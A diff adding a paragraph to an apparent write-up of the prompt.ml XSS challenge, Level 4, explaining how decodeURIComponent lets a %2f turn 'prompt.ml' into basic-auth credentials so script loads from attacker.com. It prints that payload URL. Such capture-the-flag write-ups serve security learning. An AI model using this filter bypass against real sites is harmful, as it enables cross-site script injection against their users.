@@ -125,6 +125,11 @@ function escape(input) {
 
 ## [Level 4]
 
+Level 4 requires you to bypass the regular expression to submit an external request to execute the JavaScript. However the fundamental problem with the escape function is that it decodes the user supplied input by using decodeURIComponent function. In this case we can trick the browser into believing that the prompt.ml part belongs to the basic authentication part of the URL i.e. http://user:password/@attacker.com by supplying %2f which would be decoded to "/" because of the decodeURIComponent function hence the complete url will become -
+**http://prompt.ml%2f@attacker.com. **. 
+
+Note: The more shorter the domain you own, the more shorter would be the solution. 
+
 ### Code
 ```javascript
 function escape(input) {
